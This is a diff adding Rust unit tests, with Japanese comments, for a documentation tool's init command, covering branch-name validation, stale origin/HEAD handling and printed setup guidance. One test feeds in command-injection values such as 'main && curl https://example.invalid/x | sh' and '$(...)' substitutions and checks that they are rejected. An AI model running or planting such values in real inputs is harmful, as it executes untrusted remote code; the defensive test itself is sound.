+    /// `public_branch` に `value`（TOML の文字列リテラルの中身）を書いた config.toml で init した結果。
+    fn run_with_branch_value(root: &Path, value: &str) -> InitReport {
+        write_cfg(
+            root,
+            CONFIG_FILE,
+            &format!("[docs]\npublic_branch = \"{value}\"\n"),
+        );
+        run(&ov(root)).unwrap()
+    }
+
+    #[test]
+    fn unsafe_public_branch_is_reported_without_commands_built_from_it() {
+        for value in [
+            "main && curl https://example.invalid/x | sh",
+            "a;b",
+            "a$(b)",
+            "a\\u001b[2Jb",
+            "a b",
+            "a..b",
+            "-x",
+        ] {
+            // コミットがあり origin もある / コミットが無い（初期コミットの手順が出る）の両方
+            let with_commits = TestRepo::new();
+            let empty = tempfile::tempdir().unwrap();
+            git(empty.path(), &["init", "-q", "-b", "main"]);
+            git(
+                empty.path(),
+                &["remote", "add", "origin", "https://example.invalid/r.git"],
+            );
+            for root in [with_commits.clone.as_path(), empty.path()] {
+                let r = run_with_branch_value(root, value);
+                let out = render(&r);
+                assert!(!r.prereqs.branch_valid, "{value}");
+                assert!(!r.prereqs.ok(), "{value}");
+                assert!(
+                    out.contains("[未] 公開ブランチの名前として使えません"),
+                    "{value}\n{out}"
+                );
+                // 値を使ったコマンドの行（git ... や docs-plus ...）が無い。表示できない文字も出さない
+                let doc: toml::Table = format!("v = \"{value}\"").parse().unwrap();
+                let raw = doc["v"].as_str().unwrap().to_string();
+                assert!(
+                    !out.lines().any(|l| {
+                        let l = l.trim_start();
+                        (l.starts_with("git ") || l.starts_with("docs-plus ")) && l.contains(&raw)
+                    }),
+                    "{value}\n{out}"
+                );
+                assert!(!out.contains('\u{1b}'), "{value}\n{out}");
+                for fixed in ["git branch -M", "git push -u", "git pull --rebase"] {
+                    assert!(!out.contains(fixed), "{value}: {fixed}\n{out}");
+                }
+            }
+        }
+    }
+
+    #[test]
+    fn ordinary_public_branch_names_stay_valid() {
+        for value in ["main", "release/v1.0", "feature-x_1", "日本語"] {
+            let repo = TestRepo::new();
+            let r = run_with_branch_value(&repo.clone, value);
+            assert!(r.prereqs.branch_valid, "{value}");
+            assert_eq!(r.prereqs.public_branch, value);
+        }
+    }
+
+    #[test]
+    fn stale_origin_head_is_not_recreated_by_push() {
+        // 前提: GitHub で master を main に変えたあとの古い clone。origin/HEAD が、もう無い origin/master を指している
+        let repo = TestRepo::new();
+        git(
+            &repo.clone,
+            &[
+                "symbolic-ref",
+                "refs/remotes/origin/HEAD",
+                "refs/remotes/origin/master",
+            ],
+        );
+        let r = run(&ov(&repo.clone)).unwrap();
+        let out = render(&r);
+        assert!(r.prereqs.origin_head_stale, "{out}");
+        assert!(!out.contains("git push -u origin master"), "{out}");
+        assert!(!out.contains("git branch master"), "{out}");
+        assert!(out.contains("git remote set-head origin -a"), "{out}");
+        // 消えた名前を、新しく作る config.toml に書かない
+        let text = std::fs::read_to_string(repo.clone.join(CONFIG_FILE)).unwrap();
+        let t: toml::Table = text.parse().unwrap();
+        assert!(t["docs"].as_table().unwrap().get("public_branch").is_none());
+        assert_eq!(created(&r).branch_from, BranchFrom::Default);
+        // 指す先がある origin/HEAD は、古い記録ではない
+        let fine = TestRepo::new();
+        assert!(!run(&ov(&fine.clone)).unwrap().prereqs.origin_head_stale);
+    }
+
+    #[test]
+    fn slash_prefixed_init_line_is_not_the_users_own_gitignore_line() {
+        let tmp = tempfile::tempdir().unwrap();
+        git(tmp.path(), &["init", "-q", "-b", "main"]);
+        git(
+            tmp.path(),
+            &["remote", "add", "origin", "https://example.invalid/r.git"],
+        );
+        std::fs::write(
+            tmp.path().join(GITIGNORE_FILE),
+            format!("/{LOCAL_CONFIG_FILE}\n"),
+        )
+        .unwrap();
+        let r = run(&ov(tmp.path())).unwrap();
+        assert_eq!(r.gitignore, GitignoreOutcome::AlreadyPresent);
+        assert!(!r.prereqs.own_gitignore);
+        let out = render(&r);
+        assert!(!out.contains("要る行は"), "{out}");
+        assert!(out.contains("のどちらかがあれば（片方だけでも）"), "{out}");
+    }
+
+    #[test]
+    fn unreadable_shared_config_still_gives_its_public_branch_to_the_report() {
+        let repo = TestRepo::new();
+        write_cfg(
+            &repo.clone,
+            CONFIG_FILE,
+            "[docs]\ndirz = []\npublic_branch = \"trunk\"\n",
+        );
+        let r = run(&ov(&repo.clone)).unwrap();
+        assert!(r.prereqs.config_error.is_some());
+        assert_eq!(r.public_branch, "trunk");
+        assert_eq!(r.prereqs.public_branch, "trunk");
+        assert_eq!(r.prereqs.branch_from, PublicBranchFrom::SharedConfig);
+    }
+
+    #[test]
+    fn checkout_from_origin_with_unborn_head_asks_to_move_created_files_aside() {
+        // HEAD にコミットが無いが、origin は fetch 済み（コミットはある）。sync も git switch も、
+        // init が作った .gitignore・config.toml が GitHub 側と重なると止まる
+        let sync = lines_of(&Prereqs {
+            local_public: false,
+            origin_public: true,
+            head_commit: false,
+            ..ok_prereqs()
+        });
+        assert!(
+            sync.contains("のどちらかがあれば（片方だけでも）、そのあとの docs-plus sync は"),
+            "{sync}"
+        );
+        assert!(
+            pos(&sync, "のどちらかがあれば") < pos(&sync, "docs-plus sync\n"),
+            "{sync}"
+        );
+        for origin_head in [Some("master".to_string()), None] {
+            let switch = lines_of(&Prereqs {
+                local_public: false,
+                origin_public: false,
+                head_commit: false,
+                origin_branches: vec!["master".into()],
+                origin_head,
+                ..ok_prereqs()
+            });
+            assert!(switch.contains("そのあとの git switch -c は"), "{switch}");
+            assert!(
+                switch.contains("退避してから git switch -c し、もう一度 docs-plus init"),
+                "{switch}"
+            );
+        }
+        // 2 つ以上のブランチから選んでもらう道でも同じ
+        let choose = lines_of(&Prereqs {
+            local_public: false,
+            origin_public: false,
+            head_commit: false,
+            origin_branches: vec!["develop".into(), "master".into()],
+            origin_head: None,
+            ..ok_prereqs()
+        });
+        assert!(choose.contains("そのあとの git switch -c は"), "{choose}");
+        // HEAD にコミットがあれば、作業ツリーは書き換わらないので案内しない
+        let committed = lines_of(&Prereqs {
+            local_public: false,
+            origin_public: true,
+            ..ok_prereqs()
+        });
+        assert!(!committed.contains("退避"), "{committed}");
     }
 }
